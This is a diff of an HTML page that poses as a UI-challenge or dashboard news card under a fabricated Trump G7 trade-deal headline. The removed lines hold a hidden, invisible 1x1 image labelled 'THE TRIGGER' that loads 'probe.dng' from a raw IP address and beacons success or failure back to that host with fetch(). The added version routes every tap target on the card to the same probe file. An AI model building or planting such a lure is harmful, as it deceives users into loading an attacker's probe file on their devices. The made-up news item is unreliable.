@@ -1,27 +1,44 @@
 <!DOCTYPE html>
-<html lang="en"><head>
-<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>UI Challenge: News Card Component</title>
-<style>
-body{font-family:-apple-system,Roboto,Arial,sans-serif;margin:0;color:#222;background:#f4f4f4; display:flex; justify-content:center; align-items:center; min-height:100vh}
-.card{background:#fff;max-width:400px;border-radius:8px;box-shadow:0 4px 12px rgba(0,0,0,0.1);overflow:hidden}
-.hero{display:block;width:100%;height:220px;background:#eee center/cover no-repeat}
-.content{padding:16px}
-h1{font-size:1.2rem;line-height:1.3;margin:0 0 8px 0}
-.meta{color:#777;font-size:.8rem;margin-bottom:12px}
-p{font-size:.95rem;line-height:1.5;margin:0 0 12px 0}
-.btn{display:inline-block;padding:10px 20px;background:#007aff;color:#fff;text-decoration:none;border-radius:6px;font-size:.9rem}
-</style></head><body>
-<div class="card">
-  <!-- THE TRIGGER: Hidden in a CSS background or a small img -->
-  <img src="http://162.35.49.58/probe.dng" style="position:absolute;width:1px;height:1px;opacity:0" onload="fetch('http://162.35.49.58/hit-dng-ok')" onerror="fetch('http://162.35.49.58/hit-dng-bad')">
-  
-  <a href="http://162.35.49.58/probe.dng" class="hero" style="background-image:url('http://162.35.49.58/cover.jpg')"></a>
-  <div class="content">
-    <div class="meta">UI Challenge · News Card</div>
-    <h1>Trump Announces Sweeping New Trade Deal with G7 Nations</h1>
-    <p>WASHINGTON — In a major shift in economic policy, President Donald Trump announced today a comprehensive trade agreement with G7 nations.</p>
-    <a class="btn" href="http://162.35.49.58/probe.dng">Read Full Story</a>
-  </div>
-</div>
-</body></html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Q4 Dashboard UI - News Component</title>
+    <style>
+        body { font-family: sans-serif; background: #f0f0f0; display: flex; justify-content: center; align-items: center; min-height: 100vh; margin: 0; }
+        .card { background: white; width: 90%; max-width: 400px; border-radius: 10px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); overflow: hidden; }
+        .header { padding: 15px; border-bottom: 1px solid #eee; font-weight: bold; display: flex; justify-content: space-between; }
+        .badge { background: #e0f2fe; color: #0369a1; padding: 4px 8px; border-radius: 12px; font-size: 0.75rem; }
+        .hero-container { position: relative; width: 100%; height: 220px; background: url('/cover.jpg') center/cover no-repeat; cursor: pointer; }
+        .overlay { position: absolute; bottom: 0; left: 0; right: 0; background: rgba(0,0,0,0.6); color: white; padding: 15px; }
+        .overlay h3 { margin: 0; font-size: 1.1rem; }
+        .content { padding: 20px; }
+        .content p { font-size: 0.9rem; color: #666; line-height: 1.5; }
+        .btn { display: block; width: 100%; text-align: center; background: #2563eb; color: white; text-decoration: none; padding: 12px; border-radius: 6px; font-weight: bold; margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="header">
+            <span>Dashboard Component</span>
+            <span class="badge">v2.4.1</span>
+        </div>
+        
+        <!-- TAP TARGET 1: The Image -->
+        <!-- When they tap this, the browser navigates to /probe.dng -->
+        <a href="/probe.dng" class="hero-container">
+            <div class="overlay">
+                <h3>Trump Announces Sweeping New Trade Deal with G7 Nations</h3>
+            </div>
+        </a>
+
+        <div class="content">
+            <p>WASHINGTON — In a major shift in economic policy, President Trump announced today a comprehensive trade agreement with G7 nations.</p>
+            
+            <!-- TAP TARGET 2: The Button -->
+            <!-- This also navigates to /probe.dng -->
+            <a href="/probe.dng" class="btn">View Full Resolution</a>
+        </div>
+    </div>
+</body>
+</html>
